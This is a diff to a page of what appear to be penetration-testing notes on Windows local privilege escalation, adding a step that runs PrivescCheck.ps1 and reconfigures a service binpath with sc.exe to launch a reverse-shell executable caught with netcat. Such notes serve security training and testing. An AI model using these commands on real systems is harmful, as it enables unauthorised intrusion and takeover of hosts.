@@ -150,7 +150,17 @@ $com.Document.ActiveView.ExecuteShellCommand('cmd.exe', $null, '/c calc.exe', '7
 whoami /priv
 # Look for: SeImpersonatePrivilege, SeAssignPrimaryTokenPrivilege
 ```
+## 7.4 PrivescCheck.ps1
 
+```powershell
+# Upload PrivescCheck.ps1 vi winrm and check the escalation path. 
+. .\PrivescCheck.ps1; Invoke-PrivescCheck
+
+# Check binpath of the service to run reverse shell and start the service we found. 
+sc.exe config $USER binpath="C:\Windows\System32\cmd.exe /c C:\ProgramData\shell.exe"
+
+# upload shell.exe and listen with netcat. 
+```
 ---
 
 [← Prev: 06 — ACL / DACL Abuse](06-acl-dacl-abuse.md) | [Next: 08 — Domain Privilege Escalation →](08-domain-privilege-escalation.md)
